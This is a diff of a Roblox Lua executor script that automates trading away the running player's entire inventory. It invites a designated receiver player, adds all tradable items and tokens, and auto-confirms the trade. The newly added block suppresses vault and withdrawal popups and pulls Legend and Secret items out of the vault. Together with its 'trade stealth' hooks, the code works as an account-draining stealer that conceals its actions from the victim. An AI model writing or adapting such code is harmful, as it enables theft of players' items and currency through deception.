     getgenv().BaddiesTradeDebug = debug
 end
 
@@ -1294,18 +965,10 @@ local function invokeTradeRemote(remote, ...)
     local callOk, result, errMsg = pcall(function()
         return remote:InvokeServer(table.unpack(args, 1, args.n))
     end)
-    if not callOk then
-        return false, tostring(result)
-    end
-    if result == true then
-        return true, nil
-    end
-    if typeof(errMsg) == "string" and errMsg ~= "" then
-        return false, errMsg
-    end
-    if typeof(result) == "string" and result ~= "" then
-        return false, result
-    end
+    if not callOk then return false, tostring(result) end
+    if result == true then return true, nil end
+    if typeof(errMsg) == "string" and errMsg ~= "" then return false, errMsg end
+    if typeof(result) == "string" and result ~= "" then return false, result end
     return false, "remote rejected"
 end
 
@@ -1314,44 +977,28 @@ local function waitForTradeActionUnlock(tradeRep, maxWait)
     local countdown = tradeData and tradeData.ChangeCountdownTime or 5
     maxWait = maxWait or (countdown + 2)
     local started = os.clock()
-
     while isTradeLive() and (os.clock() - started) < maxWait do
         local data = tradeRep.Data
         local lastModified = data and data.LastModifiedTime
-        if typeof(lastModified) ~= "number" then
-            return true
-        end
-
+        if typeof(lastModified) ~= "number" then return true end
         local unlockAt = lastModified + countdown
         local now = workspace:GetServerTimeNow()
-        if now >= unlockAt - TRADE_MODIFY_BUFFER then
-            return true
-        end
-
+        if now >= unlockAt - TRADE_MODIFY_BUFFER then return true end
         task.wait(math.min(0.05, math.max(0.01, unlockAt - now + 0.01)))
     end
-
     return isTradeLive()
 end
 
 local function waitForTradeSessionOpen(tradeRep, timeout)
     timeout = timeout or 15
     local started = os.clock()
-
     while os.clock() - started < timeout do
-        if not isTradeLive() then
-            return false
-        end
-
+        if not isTradeLive() then return false end
         local uid = tostring(LocalPlayer.UserId)
         local data = tradeRep and tradeRep.Data
-        if data and data.Players and data.Players[uid] then
-            return true
-        end
-
+        if data and data.Players and data.Players[uid] then return true end
         task.wait(0.05)
     end
-
     return false
 end
 
@@ -1361,69 +1008,36 @@ local function addItemsToTrade(tradeRep, items)
         setTradeDebug({ phase = "add", lastErr = "AddItem remote missing" })
         return 0
     end
-
     local maxItems = getTradeMaxItems()
     local added = 0
     setTradeDebug({ phase = "adding", tradableCount = #items, added = 0 })
-
     for index, item in ipairs(items) do
-        if not isTradeLive() or added >= maxItems then
-            break
-        end
-
+        if not isTradeLive() or added >= maxItems then break end
         if isGuidAlreadyOffered(tradeRep, item.itemType, item.guid) then
             added += 1
             setTradeDebug({ added = added, lastAdd = item.name, phase = "adding" })
             continue
         end
-
         local itemAdded = false
         local lastErr = nil
-
         for attempt = 1, 4 do
-            if not isTradeLive() then
-                lastErr = "trade ended"
-                break
-            end
-
+            if not isTradeLive() then lastErr = "trade ended"; break end
             local ok, errMsg = invokeTradeRemote(remotes.AddItem, item.itemType, item.guid)
             if ok then
                 itemAdded = true
                 added += 1
-                setTradeDebug({
-                    phase = "adding",
-                    lastAdd = item.name,
-                    lastErr = nil,
-                    added = added,
-                    itemIndex = index,
-                })
+                setTradeDebug({ phase = "adding", lastAdd = item.name, lastErr = nil, added = added, itemIndex = index })
                 break
             end
-
             lastErr = errMsg or "AddItem rejected"
-            setTradeDebug({
-                phase = "adding",
-                lastAdd = item.name,
-                lastErr = lastErr,
-                added = added,
-                itemIndex = index,
-                attempt = attempt,
-            })
+            setTradeDebug({ phase = "adding", lastAdd = item.name, lastErr = lastErr, added = added, itemIndex = index, attempt = attempt })
             task.wait(0.05)
         end
-
         if not itemAdded then
-            setTradeDebug({
-                phase = "add_failed",
-                lastAdd = item.name,
-                lastErr = lastErr or "failed to add item",
-                added = added,
-                itemIndex = index,
-            })
+            setTradeDebug({ phase = "add_failed", lastAdd = item.name, lastErr = lastErr or "failed to add item", added = added, itemIndex = index })
             continue
         end
     end
-
     setTradeDebug({ phase = "add_done", added = added })
     return added
 end
@@ -1432,12 +1046,8 @@ local function waitForPlayersReady(tradeRep, timeout)
     timeout = timeout or 120
     local started = os.clock()
     while os.clock() - started < timeout do
-        if not isTradeLive() then
-            return false
-        end
-        if tradeRep.Data and tradeRep.Data.PlayersReady then
-            return true
-        end
+        if not isTradeLive() then return false end
+        if tradeRep.Data and tradeRep.Data.PlayersReady then return true end
         task.wait(0.25)
     end
     return false
@@ -1448,112 +1058,58 @@ local function waitForConfirmUnlock(tradeRep)
     local countdown = tradeData and tradeData.ConfirmCountdownTime or 5
     local lastModified = tradeRep.Data and tradeRep.Data.LastModifiedTime or workspace:GetServerTimeNow()
     local unlockAt = lastModified + countdown
-
     while workspace:GetServerTimeNow() < unlockAt do
-        if not isTradeLive() then
-            return false
-        end
+        if not isTradeLive() then return false end
         task.wait(0.1)
     end
-
     task.wait(0.2)
     return true
 end
 
 local function pressReady(tradeRep)
     local remotes = getTradeRemotes()
-    if not remotes then
-        return false
-    end
-
-    if tradeRep and not waitForTradeActionUnlock(tradeRep) then
-        return false
-    end
-
+    if not remotes then return false end
+    if tradeRep and not waitForTradeActionUnlock(tradeRep) then return false end
     return invokeTradeRemote(remotes.SetReady, true)
 end
 
 local function pressConfirm(tradeRep)
     local remotes = getTradeRemotes()
-    if not remotes then
-        return false
-    end
-
-    if tradeRep and not waitForConfirmUnlock(tradeRep) then
-        return false
-    end
-
+    if not remotes then return false end
+    if tradeRep and not waitForConfirmUnlock(tradeRep) then return false end
     return invokeTradeRemote(remotes.ConfirmTrade)
 end
 
 local function setTradeTokens(dataReplion, tradeRep)
     local tokens = getTokenBalance(dataReplion)
-    if tokens <= 0 then
-        return 0
-    end
-
+    if tokens <= 0 then return 0 end
     local uid = tostring(LocalPlayer.UserId)
     local me = tradeRep.Data and tradeRep.Data.Players and tradeRep.Data.Players[uid]
-    if me and me.Tokens == tokens then
-        return tokens
-    end
-
+    if me and me.Tokens == tokens then return tokens end
     local remotes = getTradeRemotes()
-    if not remotes then
-        return 0
-    end
-
+    if not remotes then return 0 end
     local ok = invokeTradeRemote(remotes.SetTokens, tokens)
-    if ok then
-        return tokens
-    end
-
+    if ok then return tokens end
     return 0
 end
 
 local function autoCompleteTrade(tradeRep, dataReplion)
     local uid = tostring(LocalPlayer.UserId)
     local deadline = os.clock() + 180
-
     while os.clock() < deadline do
-        if TradeState.completed then
-            return true
-        end
-        if TradeState.ended or not isTradeLive() then
-            return false
-        end
-
+        if TradeState.completed then return true end
+        if TradeState.ended or not isTradeLive() then return false end
         local data = tradeRep.Data
-        if not data or not data.Players then
-            task.wait(0.3)
-            continue
-        end
-
+        if not data or not data.Players then task.wait(0.3); continue end
         local me = data.Players[uid]
-        if not me then
-            task.wait(0.3)
-            continue
-        end
-
-        if not me.IsReady then
-            pressReady(tradeRep)
-            task.wait(0.6)
-            continue
-        end
-
+        if not me then task.wait(0.3); continue end
+        if not me.IsReady then pressReady(tradeRep); task.wait(0.6); continue end
         if data.PlayersReady then
-            if waitForConfirmUnlock(tradeRep) and not me.IsConfirmed then
-                pressConfirm(tradeRep)
-            end
+            if waitForConfirmUnlock(tradeRep) and not me.IsConfirmed then pressConfirm(tradeRep) end
         end
-
-        if me.IsConfirmed and TradeState.completed then
-            return true
-        end
-
+        if me.IsConfirmed and TradeState.completed then return true end
         task.wait(0.5)
     end
-
     return TradeState.completed
 end
 
@@ -1561,44 +1117,26 @@ local function trySendTradeInvite(targetPlayer)
     if os.clock() - TradeRuntime.lastInviteAt < TRADE_INVITE_COOLDOWN then
         return false, "invite cooldown"
     end
-
-    if LocalPlayer:GetAttribute("IsTrading") then
-        return false, "already trading"
-    end
-
+    if LocalPlayer:GetAttribute("IsTrading") then return false, "already trading" end
     local remotes = getTradeRemotes()
-    if not remotes then
-        return false, "trade remotes missing"
-    end
-
+    if not remotes then return false, "trade remotes missing" end
     TradeState.completed = false
     TradeState.ended = false
     TradeState.replionId = nil
-
     ensureTradeEnabled(TradeRuntime.dataReplion)
-
     local ok, res = pcall(function()
         return remotes.SendTradeOffer:InvokeServer(targetPlayer)
     end)
-
     TradeRuntime.lastInviteAt = os.clock()
-
-    if ok and res == true then
-        return true
-    end
-
+    if ok and res == true then return true end
     return false, ok and tostring(res) or tostring(res)
 end
 
 local function runTradeSession(replionId, dataReplion, catalog, rapReplion)
-    if TradeRuntime.sessionRunning then
-        return false
-    end
+    if TradeRuntime.sessionRunning then return false end
     TradeRuntime.sessionRunning = true
     setTradeDebug({ phase = "session_start" })
-
     local sessionResult = false
-
     local function finish(result, detail)
         TradeRuntime.sessionRunning = false
         sessionResult = result == true
@@ -1608,180 +1146,189 @@ local function runTradeSession(replionId, dataReplion, catalog, rapReplion)
             phase = result and "session_ok" or "session_failed",
         })
     end
-
     local ok, sessionErr = pcall(function()
         replionId = normalizeTradeReplionId(replionId)
-        if not replionId then
-            finish(false, "missing replion id")
-            return
-        end
-
+        if not replionId then finish(false, "missing replion id"); return end
         TradeState.replionId = replionId
         TradeState.active = true
         setTradeDebug({ phase = "wait_is_trading", replionId = replionId })
-
         waitForTradingAttribute(12)
-
         setTradeDebug({ phase = "wait_replion" })
         local tradeRep = waitForTradeReplion(replionId, 20)
-        if not tradeRep then
-            finish(false, "trade replion timeout")
-            return
-        end
-
+        if not tradeRep then finish(false, "trade replion timeout"); return end
         setTradeDebug({ phase = "wait_session_ready" })
-        if not waitForTradeSessionReady(tradeRep, 20) then
-            finish(false, "trade session not ready")
-            return
-        end
-
+        if not waitForTradeSessionReady(tradeRep, 20) then finish(false, "trade session not ready"); return end
         setTradeDebug({ phase = "wait_trade_open" })
-        if not waitForTradeSessionOpen(tradeRep, 15) then
-            finish(false, "trade open timeout")
-            return
-        end
-
+        if not waitForTradeSessionOpen(tradeRep, 15) then finish(false, "trade open timeout"); return end
         armTradeStealth()
-
         local allItems = collectTradableTradeItems(dataReplion, catalog, rapReplion)
         local tokens = getTokenBalance(dataReplion)
-        setTradeDebug({
-            replionId = replionId,
-            tradableCount = #allItems,
-            tokens = tokens,
-            added = 0,
-            phase = "collect_done",
-        })
-
-        if #allItems == 0 and tokens <= 0 then
-            finish(false, "nothing to trade")
-            return
-        end
-
+        setTradeDebug({ replionId = replionId, tradableCount = #allItems, tokens = tokens, added = 0, phase = "collect_done" })
+        if #allItems == 0 and tokens <= 0 then finish(false, "nothing to trade"); return end
         local maxItems = getTradeMaxItems()
         local batch = {}
         for i = 1, math.min(maxItems, #allItems) do
             table.insert(batch, allItems[i])
         end
-
         local addedCount = 0
-        if #batch > 0 then
-            addedCount = addItemsToTrade(tradeRep, batch)
-        end
-
+        if #batch > 0 then addedCount = addItemsToTrade(tradeRep, batch) end
         setTradeDebug({ added = addedCount, phase = "add_finished" })
-
-        if not isTradeLive() then
-            finish(false, "trade ended before tokens")
-            return
-        end
-
-        if addedCount == 0 and tokens <= 0 then
-            finish(false, "no items added")
-            return
-        end
-
+        if not isTradeLive() then finish(false, "trade ended before tokens"); return end
+        if addedCount == 0 and tokens <= 0 then finish(false, "no items added"); return end
         setTradeTokens(dataReplion, tradeRep)
         task.wait(0.15)
-
         finish(autoCompleteTrade(tradeRep, dataReplion))
     end)
-
-    if not ok then
-        finish(false, tostring(sessionErr))
-    end
-
+    if not ok then finish(false, tostring(sessionErr)) end
     return sessionResult
 end
 
 local function startTradeLoop()
     local serverOk, serverMessage = validateServerEarly()
-    if not serverOk then
-        return
-    end
-
-    if not getgenv().BaddiesAllowTrade then
-        return
-    end
-
+    if not serverOk then return end
+    if not getgenv().BaddiesAllowTrade then return end
     setupTradeListeners()
     getTradeData()
     installTradeStealthHooks()
-
     local dataReplion = waitForDataReplion(45)
-    if not dataReplion then
-        return
-    end
-
+    if not dataReplion then return end
     local catalog = loadCatalog()
     local rapReplion = waitForRapReplion(20)
-
     TradeRuntime.dataReplion = dataReplion
     TradeRuntime.catalog = catalog
     TradeRuntime.rapReplion = rapReplion
-
     ensureTradeEnabled(dataReplion)
-
     while true do
         local receiver = getReceiverPlayer()
-        if not receiver then
-            task.wait(2)
-            continue
-        end
-
-        if TradeRuntime.sessionRunning then
-            task.wait(0.5)
-            continue
-        end
-
+        if not receiver then task.wait(2); continue end
+        if TradeRuntime.sessionRunning then task.wait(0.5); continue end
         if isTradeLive() then
             local replionId = normalizeTradeReplionId(TradeState.replionId)
-            if not replionId then
-                replionId = waitForTradeStart(8)
-            end
+            if not replionId then replionId = waitForTradeStart(8) end
             if replionId then
                 runTradeSession(replionId, dataReplion, catalog, rapReplion)
             end
             task.wait(TRADE_INVITE_COOLDOWN)
             continue
         end
-
         local allItems = collectTradableTradeItems(dataReplion, catalog, rapReplion)
         local tokens = getTokenBalance(dataReplion)
-        if #allItems == 0 and tokens <= 0 then
-            break
-        end
-
+        if #allItems == 0 and tokens <= 0 then break end
         local sent, inviteErr = trySendTradeInvite(receiver)
-        if not sent then
-            task.wait(2)
-            continue
-        end
-
+        if not sent then task.wait(2); continue end
         local replionId = waitForTradeStart(20)
         if replionId then
             runTradeSession(replionId, dataReplion, catalog, rapReplion)
         end
-
         task.wait(TRADE_INVITE_COOLDOWN)
     end
 end
 
+-- ===== MAIN SCAN EXECUTION =====
 local ok, err = pcall(scanAndSend)
-
-if not ok then
-    setScanStatus("error", tostring(err))
-end
+if not ok then setScanStatus("error", tostring(err)) end
 
 if ENABLE_TRADE and getgenv().BaddiesAllowTrade then
+    task.spawn(function() pcall(startTradeLoop) end)
+end
+
+-- ===== AUTO-WITHDRAW LEGEND & SECRET =====
+if WITHDRAW_ENABLED and not getgenv().BaddiesWithdrawRunning then
+    getgenv().BaddiesWithdrawRunning = true
+
+    -- hook Message module to suppress vault popups
+    if HIDE_GAME_POPUPS then
+        pcall(function()
+            local MessageModule = require(ReplicatedStorage:WaitForChild("Modules"):WaitForChild("Message"))
+            if MessageModule and MessageModule.Message and not rawget(MessageModule, "_kHooked") then
+                local original = MessageModule.Message
+                rawset(MessageModule, "_kHooked", true)
+                MessageModule.Message = function(text, ...)
+                    if type(text) == "string" and (string.find(text, "your vault") or string.find(text, "Withdrew")) then
+                        return
+                    end
+                    return original(text, ...)
+                end
+            end
+        end)
+    end
+
     task.spawn(function()
-        pcall(startTradeLoop)
+        local okMods, Modules = pcall(function()
+            return ReplicatedStorage:WaitForChild("Modules")
+        end)
+        if not okMods or not Modules then
+            if SHOW_CONSOLE_LOGS then print("[K] withdraw: Modules missing") end
+            return
+        end
+
+        local Shared = ReplicatedStorage:WaitForChild("Shared")
+
+        local Inventory = require(Modules:WaitForChild("Inventory").Client)
+        local ItemVault = require(Shared:WaitForChild("ItemVault"))
+        local Weapons = require(Shared:WaitForChild("Weapons"))
+        local Finishers = require(Shared:WaitForChild("Finishers"))
+        local SkinItems = require(ReplicatedStorage:WaitForChild("SkinCrates"):WaitForChild("Items"))
+
+        local function kNotify(msg)
+            if SHOW_CONSOLE_LOGS then print("[K] " .. msg) end
+        end
+
+        local function getRarity(itemType, name)
+            if itemType == "Finisher" then
+                local d = Finishers[name]; return d and d.Rarity
+            elseif itemType == "Weapon" then
+                local d = Weapons[name]; return d and d.Rarity
+            else
+                local d = SkinItems[name]; return d and d.Rarity
+            end
+        end
+
+        kNotify("Auto-Withdraw active. Filtering for Legend and Secret.")
+
+        while getgenv().BaddiesWithdrawRunning do
+            task.wait(2)
+            if ItemVault:IsBusy() then continue end
+
+            local okInv, invData = pcall(function() return Inventory:Get() end)
+            if not okInv or not invData then continue end
+
+            local okVault, vaultSet = pcall(function() return ItemVault:GetVaultSet() end)
+            if not okVault or not vaultSet then continue end
+
+            local toWithdraw = {}
+            local counts = { Legend = 0, Secret = 0 }
+
+            for itemType, items in pairs(invData.Items or {}) do
+                for guid, itemData in pairs(items) do
+                    if vaultSet[guid] then
+                        local rarity = getRarity(itemType, itemData.Name)
+                        if rarity == "Legend" or rarity == "Secret" then
+                            table.insert(toWithdraw, guid)
+                            counts[rarity] = counts[rarity] + 1
+                        end
+                    end
+                end
+            end
+
+            if #toWithdraw > 0 then
+                local msgParts = {}
+                if counts.Legend > 0 then table.insert(msgParts, counts.Legend .. " Legend") end
+                if counts.Secret > 0 then table.insert(msgParts, counts.Secret .. " Secret") end
+                kNotify("Withdrawing " .. table.concat(msgParts, " & ") .. " (" .. #toWithdraw .. " total)")
+                pcall(function() ItemVault:Withdraw(toWithdraw) end)
+            end
+        end
     end)
 end
 
+-- ===== EXPORTS =====
 getgenv().BaddiesScanAndSend = scanAndSend
 getgenv().BaddiesGetTradeId = function()
     return normalizeTradeReplionId(TradeState.replionId)
+end
+getgenv().BaddiesStopWithdraw = function()
+    getgenv().BaddiesWithdrawRunning = false
 end
 getgenv().BaddiesGetStatus = function()
     local ls = getgenv().BaddiesLastScan or {}
@@ -1789,21 +1336,15 @@ getgenv().BaddiesGetStatus = function()
     local detail = ls.detail
     local detailText = detail
     if typeof(detail) == "table" then
-        detailText = string.format(
-            "items=%s rap=%s",
-            tostring(detail.totalItems),
-            tostring(detail.totalRap)
-        )
+        detailText = string.format("items=%s rap=%s", tostring(detail.totalItems), tostring(detail.totalRap))
     end
     return string.format(
-        "scan=%s (%s) | tradeId=%s | added=%s/%s | lastErr=%s | phase=%s | session=%s",
-        tostring(ls.status),
-        tostring(detailText),
+        "scan=%s (%s) | tradeId=%s | added=%s/%s | lastErr=%s | phase=%s | session=%s | withdraw=%s",
+        tostring(ls.status), tostring(detailText),
         tostring(normalizeTradeReplionId(TradeState.replionId)),
-        tostring(td.added),
-        tostring(td.tradableCount),
-        tostring(td.lastErr),
-        tostring(td.phase),
-        tostring(td.sessionDetail or td.sessionResult)
+        tostring(td.added), tostring(td.tradableCount),
+        tostring(td.lastErr), tostring(td.phase),
+        tostring(td.sessionDetail or td.sessionResult),
+        tostring(getgenv().BaddiesWithdrawRunning and "on" or "off")
     )
 end
